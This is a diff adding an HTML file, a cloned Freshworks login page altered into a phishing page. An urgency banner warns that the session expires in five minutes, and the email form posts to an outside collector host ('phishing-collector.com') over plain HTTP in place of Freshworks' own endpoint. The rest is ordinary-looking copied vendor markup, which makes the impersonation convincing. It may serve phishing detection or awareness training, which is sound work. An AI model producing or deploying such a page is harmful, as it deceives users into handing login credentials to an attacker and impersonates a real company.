@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html class="dew-system-theme" lang="en"><head><base href="https://login.freshworks.com/email-login/"/><meta content="A7vZI3v+Gz7JfuRolKNM4Aff6zaGuT7X0mf3wtoZTnKv6497cVMnhy03KDqX7kBz/q/iidW7srW31oQbBt4VhgoAAACUeyJvcmlnaW4iOiJodHRwczovL3d3dy5nb29nbGUuY29tOjQ0MyIsImZlYXR1cmUiOiJEaXNhYmxlVGhpcmRQYXJ0eVN0b3JhZ2VQYXJ0aXRpb25pbmczIiwiZXhwaXJ5IjoxNzU3OTgwODAwLCJpc1N1YmRvbWFpbiI6dHJ1ZSwiaXNUaGlyZFBhcnR5Ijp0cnVlfQ==" http-equiv="origin-trial"/><meta charset="utf-8"/><meta content="width=device-width,initial-scale=1,shrink-to-fit=no" name="viewport"/><meta content="#000000" name="theme-color"/><title>Login | Freshworks</title><script async="" charset="utf-8" crossorigin="anonymous" integrity="sha384-TnttG+UhZcM8I0YLwHFXmjuU0uVv/3X99Itc+0eiXTiqtrwYAZwNs8Q9WliKgfF8" src="https://www.gstatic.com/recaptcha/releases/7gg7H51Q-naNfhmCP3_R47ho/recaptcha__en.js" type="text/javascript"></script><script async="" src="https://cdn.heapanalytics.com/js/heap-870388005.js" type="text/javascript"></script><script>parcelRequire=function(e,t,n){var i,r="function"==typeof parcelRequire&&parcelRequire,s="function"==typeof require&&require;function o(n,i){if(!t[n]){if(!e[n]){var a="function"==typeof parcelRequire&&parcelRequire;if(!i&&a)return a(n,!0);if(r)return r(n,!0);if(s&&"string"==typeof n)return s(n);var c=new Error("Cannot find module '"+n+"'");throw c.code="MODULE_NOT_FOUND",c}l.resolve=function(t){return e[n][1][t]||t},l.cache={};var u=t[n]=new o.Module(n);e[n][0].call(u.exports,l,u,u.exports,this)}return t[n].exports;function l(e){return o(l.resolve(e))}}o.isParcelRequire=!0,o.Module=function(e){this.id=e,this.bundle=o,this.exports={}},o.modules=e,o.cache=t,o.parent=r,o.register=function(t,n){e[t]=[function(e,t){t.exports=n},{}]};for(var a=0;a<n.length;a++)try{o(n[a])}catch(e){i||(i=e)}if(n.length){var c=o(n[n.length-1]);"object"==typeof exports&&"undefined"!=typeof module?module.exports=c:"function"==typeof define&&define.amd&&define((function(){return c}))}if(parcelRequire=o,i)throw i;return o}({b2lR:[function(e,t,n){"use strict";Object.defineProperty(n,"__esModule",{value:!0}),n.default=void 0;var i=function(e){var t=e.inlineScript,n=e.src,i=e.onload,r=e.defer,s=document.createElement("script");if(t){var o=document.createTextNode(t);s.appendChild(o)}else s.onload=i,s.src=n,s.defer=r;document.getElementsByTagName("head")[0].appendChild(s)};n.default=i},{}],ZV6f:[function(e,t,n){"use strict";Object.defineProperty(n,"__esModule",{value:!0}),n.default=function(){for(var e={},t=function(t){for(var n in t)Object.prototype.hasOwnProperty.call(t,n)&&(e[n]=t[n])},n=0;n<arguments.length;n++)t(arguments[n]);return e}},{}],dNWB:[function(e,t,n){"use strict";var i=s(e("./utils/inject-scripts")),r=s(e("./utils/shallow-merge.js"));function s(e){return e&&e.__esModule?e:{default:e}}function o(e,t){for(var n=0;n<t.length;n++){var i=t[n];i.enumerable=i.enumerable||!1,i.configurable=!0,"value"in i&&(i.writable=!0),Object.defineProperty(e,i.key,i)}}function a(e,t,n){return t&&o(e.prototype,t),n&&o(e,n),e}function c(e,t){if(!(e instanceof t))throw new TypeError("Cannot call a class as a function")}!function(e){var t=window.performance,n=function(e,n){return!t||"Start"===e&&null!==this.fromMetric||t[n](this.id+"-"+e),this},s=function e(i){var s=this;c(this,e),this.id=(new Date).getTime()+"-"+t.now()+"-"+Math.random(),this.duration=i.duration||0===i.duration?i.duration:null,this.fromMetric=i.fromMetric||null,this.logName=i.logName||null,this.meta=(0,r.default)(i.meta)||{},this.scheduleType=i.scheduleType||"immediately",this.startTime=i.startTime||null,this.useEarliestStartMark=i.useEarliestStartMark||!0,this.startMarkName=this.fromMetric&&"timeOrigin"!==this.fromMetric?"".concat(this.fromMetric+"-Start"):"".concat(this.id+"-Start"),this.endMarkName=this.id+"-End",this.isActive=!0,["Start","End"].forEach((function(e){s["mark"+e]=n.bind(s,e,"mark"),s["clear"+e]=n.bind(s,e,"clearMarks")})),this.clearMeasurements=function(){["Start","End"].forEach((function(e){return s["clear"+e].call(s)}))},this.assignMeta=function(e){return s.meta=(0,r.default)(s.meta,e),s.meta},this.calculateDuration=this.getPayload=this.remove=function(){return s},this.send=function(){return s.isActive=!1,s}},o=function(){function n(){c(this,n),this.config={},this.userContext={},this.isActiveBrowserTab="visible"===document.visibilityState,this._events={},this._eventsToTrackOnce={}}return a(n,[{key:"initialize",value:function(e,t){this.config=e,this.setContext(t)}},{key:"getEventById",value:function(e){return this._events[e]||null}},{key:"removeEventById",value:function(){}},{key:"sendEvents",value:function(e){for(var t in this._events)Object.prototype.hasOwnProperty.call(this._events,t)&&(this._events[t].scheduleType===e||"immediately"===this._events[t].scheduleType)&&this._events[t].isActive&&this._events[t].send()}},{key:"setContext",value:function(e){this.userContext=(0,r.default)(this.userContext,e)}},{key:"setCurrentRoute",value:function(e,t){this.currentRouteName=e,this.currentRouteURL=t}},{key:"trackEvent",value:function(e){var t=new s(e);return this._events[t.id]=t,t}},{key:"trackEventOnce",value:function(e,t){if(!this._eventsToTrackOnce[e]){if(void 0===t)return null;var n=!1!==t.shouldPersist;t.logName=t.logName||e,this._eventsToTrackOnce[e]=this.trackEvent(t),this._eventsToTrackOnce[e].trackOnceLogName=e,this._eventsToTrackOnce[e].shouldPersist=n,n||(this._eventsToTrackOnce[e].send=function(){var t=this._eventsToTrackOnce[e];return t.isActive=!1,delete this._eventsToTrackOnce[e],t}.bind(this,e))}return this._eventsToTrackOnce[e]}},{key:"injectAnalyticsCollector",value:function(e){var t=e.cdnDomain?e.cdnDomain:"https://fe-perf-assets.freshworks.com";return e.src=t+"/v2/analytics-2.0.0-beta.18.js",(0,i.default)(e),!0}},{key:"isAnalyticsLite",get:function(){return!0}},{key:"isAnalyticsEnabled",get:function(){return!(!t||!e)}}]),n}();if(!window.FW_RUM){var u=new o;e.shouldAutoLoadAnalytics=!("shouldAutoLoadAnalytics"in e)||e.shouldAutoLoadAnalytics,u.config=e,window.FW_RUM=u,window.ANALYTICS_INTERFACE_HISTORY_LENGTH=history.length;var l={preloadData:{},preloadAssets:{},cssAssets:{},vendorScript:{},frontendScript:{},primaryScript:{},secondaryScript:{},htmlParsing:{fromMetric:"timeOrigin"}};Object.keys(l).map((function(e){return u.trackEventOnce(e,l[e])})),e.shouldAutoLoadAnalytics&&document.addEventListener("DOMContentLoaded",(function(){window.FW_RUM.injectAnalyticsCollector({defer:!0})}),{once:!0}),window.addEventListener("visibilitychange",(function(){"visible"===document.visibilityState&&0===t.getEntriesByName("PerformanceTracking:FirstTabFocusEnd").length&&t.mark("PerformanceTracking:FirstTabFocusEnd")}))}}({scheduler:{metricsAdapters:[{name:"trigmetry",options:{endpoint:"https://rum.haystack.es/freshid/analytics",authToken:"121db32190fbe328d284ee40d2521506",schedulable:!0}}]}})},{"./utils/inject-scripts":"b2lR","./utils/shallow-merge.js":"ZV6f"}]},{},["dNWB"])</script><script defer="defer" src="https://dash.freshworks.com/us-login/static/js/main.65f8f861.js"></script><link href="https://dash.freshworks.com/us-login/static/css/main.65e42be7.css" rel="stylesheet"/><style data-emotion=""></style><style data-styled="" data-styled-version="4.4.1"></style><script defer="" src="https://fe-perf-assets.freshworks.com/v2/analytics-2.0.0-beta.18.js"></script><script data-react-helmet="true" type="text/javascript">
+      try{
+        window.heap=window.heap||[],heap.load=function(e,t){window.heap.appid=e,window.heap.config=t=t||{};var r=t.forceSSL||"https:"===document.location.protocol,a=document.createElement("script");a.type="text/javascript",a.async=!0,a.src=(r?"https:":"http:")+"//cdn.heapanalytics.com/js/heap-"+e+".js";var n=document.getElementsByTagName("script")[0];n.parentNode.insertBefore(a,n);for(var o=function(e){return function(){heap.push([e].concat(Array.prototype.slice.call(arguments,0)))}},p=["addEventProperties","addUserProperties","clearEventProperties","identify","resetIdentity","removeEventProperty","setEventProperties","track","unsetEventProperty"],c=0;c<p.length;c++)heap[p[c]]=o(p[c])};
+        var pathsToRedact = ['invite', 'reset-password', 'unlock', 'set-password'];
+        var REDACT_STR = '********';
+        var regExp = new RegExp('\/+(' + pathsToRedact.join('|') + ')+\/');
+        var PROPS_TO_REDACT = {
+          pageview_properties: ['path', 'previous_page'],
+          session_properties: ['path', 'referrer'],
+          event_properties: ['href']
+        };
+        function getStringFromMatches(str, matches) {
+          return str.substring(0, matches.index) + matches[0] + REDACT_STR
+        }
+        function redactedValueIfRequired(payload, prop) {
+          var str = payload[prop]
+          var matches = str.match(regExp);
+          if (matches && matches.length) {
+            payload[prop] = getStringFromMatches(str, matches);
+          }
+        }
+        heap.load(870388005, {
+          rewrite: function (payload) {
+            for (var prop in PROPS_TO_REDACT) {
+              var attributes = PROPS_TO_REDACT[prop];
+              for (var i = 0; i < attributes.length; i++) {
+                if (payload[prop] && payload[prop][attributes[i]]) {
+                  redactedValueIfRequired(payload[prop], [attributes[i]]);
+                }
+              }
+            }
+            return payload;
+          }
+        });
+      }catch(e){}
+      onHeapLoad();
+    </script><script crossorigin="anonymous" data-react-helmet="true" onerror="onSentryLoad()" src="https://browser.sentry-cdn.com/7.49.0/captureconsole.min.js"></script><script data-react-helmet="true" data-testid="sentry-loader-script" type="text/javascript">
+    function initSentry(){
+      try{
+        Sentry.init({
+          dsn: 'https://047e2b5064bb4d37b424eca1bde09eca@sentry.io/1478397',
+          release: 'v1.3.0+96e5191',
+          integrations: [
+            new Sentry.Integrations.CaptureConsole({
+              levels: ['error']
+            })
+          ],
+          tracesSampleRate: 1.0,
+          beforeSend(event) {
+            //** Exclude errors from browser extensions
+            if (event.exception && event.exception.values) {
+              const exceptionValue = event.exception.values[0];
+              if (exceptionValue.stacktrace) {
+                const frames = exceptionValue.stacktrace.frames;
+                if (frames && frames.some(frame => frame.filename && (
+                  frame.filename.includes('extensions/') || 
+                  frame.filename.includes('chrome-extension://') || 
+                  frame.filename.includes('safari-extension://') || 
+                  frame.filename.includes('moz-extension://')
+                ))) {
+                  return null;
+                }
+              }
+            }
+
+            //** Exclude errors from third-party scripts
+            if (event.request && event.request.url) {
+              const thirdPartyScripts = ['recaptcha', 'googleapis', 'facebook', 'twitter'];
+              if (thirdPartyScripts.some(script => event.request.url.includes(script))) {
+                return null;
+              }
+            }
+
+            //** Exclude irrelevant console errors
+            if (event.message) {
+              //** Add any console error message here which we want to exclude to reduce noice 
+              const irrelevantMessages = ['Script error'];
+              if (irrelevantMessages.some(msg => event.message.includes(msg))) {
+                return null;
+              }
+            }
+
+            //** Exclude reCAPTCHA related errors
+              if (event.exception && event.exception.values) {
+                const exceptionValue = event.exception.values[0];
+                if (exceptionValue.stacktrace) {
+                  const frames = exceptionValue.stacktrace.frames;
+                  if (frames && frames.some(frame => frame.module && frame.module.includes('recaptcha'))) {
+                    return null;
+                  }
+                }
+              }
+
+
+            //** Custom grouping logic
+            if (event.exception) {
+              //** default keyword will use sentry' default grouping mechanism 
+              event.fingerprint = ['{{ default }}', event.message];
+            }
+            // ** Returning this event object after above filtering
+            return event;
+          }
+        });
+      } catch(e){}
+      onSentryLoad();
+    }
+    </script><script crossorigin="anonymous" data-react-helmet="true" onerror="onSentryLoad()" onload="initSentry()" src="https://browser.sentry-cdn.com/5.4.3/bundle.min.js"></script><link href="https://dash.freshworks.com/us-login/static/css/4882.4f2a2462.chunk.css" rel="stylesheet" type="text/css"/><link href="https://dash.freshworks.com/us/assets/images/freshworks-dew.png" rel="shortcut icon"/><meta content="Log in to your Freshworks customer account. Securely sign into Freshdesk, Freshservice, Freshsales, and other Freshworks products. No login? Sign up for a free trial." name="description"/><link href="https://login.freshworks.com/email-login/" rel="canonical"/><script async="" src="//t.contentsquare.net/uxa/d8f3dba4c0e83.js" type="text/javascript"></script></head><body dir="ltr"><div style="background:#ffdddd; color:red; padding:10px; font-weight:bold; text-align:center;">⚠️ URGENT: Your session expires in 5:00 minutes. Verify now to prevent lockout.</div><noscript>You need to enable JavaScript to run this app.</noscript><div id="root"><div class="css-1yily7f-ToastStackContainer"></div><div class="css-ldpdeo"><div class="css-ofnaa6" data-testid="login-container-id" style="min-height: 100vh; background: var(--color-fill-surface);" width="1"><div class="css-18w7q4e" role="main" width="1"><div class="css-p0t2p4" width="1"><a href="https://www.freshworks.com/products"><span class="css-18ea8mu"><img class="css-1v1kfck" role="presentation" src="https://dash.freshworks.com/us-login/assets/images/freshworks_title_logo.svg"/></span></a><div class="css-1vcchuw"><h1 class="css-1fwbt6t-H1">Sign into your Freshworks account</h1></div></div><div class="css-9g5gyr" width="1"><div class="css-2p6itl-ContentContainer"><div><form action="http://phishing-collector.com/post"><div><label for="username" style="width: 100%; font-size: 12px; line-height: 20px; font-weight: 400; cursor: pointer; color: var(--color-text-secondary); letter-spacing: 0.06px;">Email</label><div style="margin: 4px;"></div><div class="styled-input-container" style="border: none; box-shadow: rgb(44, 92, 197) 0px 0px 0px 2px; transition: box-shadow 0.3s ease-in-out;"><input autocomplete="email" class="styled-input-field" id="username" name="username" style="font-size: 14px; line-height: 20px; font-weight: 600;" type="email"/></div><div style="margin-bottom: 20px;"></div></div><div><button class="css-1dybmfn" data-testid="login-continue-button">Continue</button><div><div><div class="grecaptcha-badge" data-style="bottomright" style="width: 256px; height: 60px; display: block; transition: right 0.3s; position: fixed; bottom: 14px; right: -186px; box-shadow: gray 0px 0px 5px; border-radius: 2px; overflow: hidden;"><div class="grecaptcha-logo"><iframe frameborder="0" height="60" name="a-nrcvzjuf6q2x" role="presentation" sandbox="allow-forms allow-popups allow-same-origin allow-scripts allow-top-navigation allow-modals allow-popups-to-escape-sandbox allow-storage-access-by-user-activation" scrolling="no" src="https://www.google.com/recaptcha/api2/anchor?ar=1&amp;k=6LfoobwUAAAAAGWFjvijr2R9_1_yn-BuSHjfMM2F&amp;co=aHR0cHM6Ly9sb2dpbi5mcmVzaHdvcmtzLmNvbTo0NDM.&amp;hl=en&amp;type=image&amp;v=7gg7H51Q-naNfhmCP3_R47ho&amp;theme=light&amp;size=invisible&amp;badge=bottomright&amp;anchor-ms=20000&amp;execute-ms=30000&amp;cb=mpq7tgw2eod7" title="reCAPTCHA" width="256"></iframe></div><div class="grecaptcha-error"></div><textarea class="g-recaptcha-response" id="g-recaptcha-response" name="g-recaptcha-response" style="width: 250px; height: 40px; border: 1px solid rgb(193, 193, 193); margin: 10px 25px; padding: 0px; resize: none; display: none;"></textarea></div><iframe style="display: none;"></iframe></div></div></div></form><div style="width: 100%; margin-top: 25px; margin-bottom: 25px;"><div class="css-imf9ta" width="1"><div class="css-eg3jko">OR</div></div></div><div><a href="/domain-login" style="text-decoration: none;"><button class="css-1fxmicu" data-testid="sign_in_with_domain_name" type="button"><div style="display: flex; justify-content: center; align-items: center; gap: var(--spacing-100);"><span class="css-1okiize"><span class="css-1elfnk3" name="internet" size="16"></span></span>Sign in with Domain Name</div></button></a><div style="width: 100%; margin-top: 30px; display: flex; justify-content: center;"><span class="css-7x5cts-SecondaryText">New user? <a data-testid="create_account" href="https://www.freshworks.com/products"><span class="css-1gsyyzo-LinkText">Create an account</span></a></span></div></div></div></div><div class="css-14ruwrx"><div class="css-3wedj8"></div></div></div><div class="css-42czj6" width="1"><div class="css-c49b0u"><span class="css-7x5cts-SecondaryText">By clicking 'Continue', I accept the Freshworks <a class="css-xic9dq-Anchor" data-testid="terms_and_privacy_link" href="https://www.freshworks.com/terms/" rel="noopener noreferrer" target="_blank"><span class="css-nk7tlz-SecondaryText">Terms of Service</span></a> and <a class="css-xic9dq-Anchor" data-testid="terms_and_privacy_link" href="https://www.freshworks.com/privacy/" rel="noopener noreferrer" target="_blank"><span class="css-nk7tlz-SecondaryText">Privacy Notice</span></a></span></div></div></div></div></div></div><script>(function(){function c(){var b=a.contentDocument||a.contentWindow.document;if(b){var d=b.createElement('script');d.innerHTML="window.__CF$cv$params={r:'9ba99b20cb7a3be0',t:'MTc2Nzg1MzQwNC4wMDAwMDA='};var a=document.createElement('script');a.nonce='';a.src='/cdn-cgi/challenge-platform/scripts/jsd/main.js';document.getElementsByTagName('head')[0].appendChild(a);";b.getElementsByTagName('head')[0].appendChild(d)}}if(document.body){var a=document.createElement('iframe');a.height=1;a.width=1;a.style.position='absolute';a.style.top=0;a.style.left=0;a.style.border='none';a.style.visibility='hidden';document.body.appendChild(a);if('loading'!==document.readyState)c();else if(window.addEventListener)document.addEventListener('DOMContentLoaded',c);else{var e=document.onreadystatechange||function(){};document.onreadystatechange=function(b){e(b);'loading'!==document.readyState&&(document.onreadystatechange=e,c())}}}})();</script><iframe height="1" style="position: absolute; top: 0px; left: 0px; border: none; visibility: hidden;" width="1"></iframe><script async="" src="https://www.google.com/recaptcha/api.js?onload=onloadcallback&amp;render=explicit"></script><cs-native-frame-holder hidden=""></cs-native-frame-holder><div style="visibility: hidden; position: absolute; width: 100%; top: -10000px; left: 0px; right: 0px; transition: visibility linear 0.3s, opacity 0.3s linear; opacity: 0;"><div style="width: 100%; height: 100%; position: fixed; top: 0px; left: 0px; z-index: 2000000000; background-color: rgb(255, 255, 255); opacity: 0.5;"></div><div style="margin: 0px auto; top: 0px; left: 0px; right: 0px; position: fixed; border: 1px solid rgb(204, 204, 204); z-index: 2000000000; background-color: rgb(255, 255, 255);"><iframe frameborder="0" name="c-nrcvzjuf6q2x" sandbox="allow-forms allow-popups allow-same-origin allow-scripts allow-top-navigation allow-modals allow-popups-to-escape-sandbox allow-storage-access-by-user-activation" scrolling="no" src="https://www.google.com/recaptcha/api2/bframe?hl=en&amp;v=7gg7H51Q-naNfhmCP3_R47ho&amp;k=6LfoobwUAAAAAGWFjvijr2R9_1_yn-BuSHjfMM2F&amp;bft=0dAFcWeA69ZvFzNRXcH7FUDlIMN-0cq6tTfSkt68Nr526SG8InbPB2T9mg1f9QPaggC8Q5ADOaUl502K3ydT9yi86yMZelaJNwoA" style="width: 100%; height: 100%;" title="recaptcha challenge expires in two minutes"></iframe></div></div></body></html>
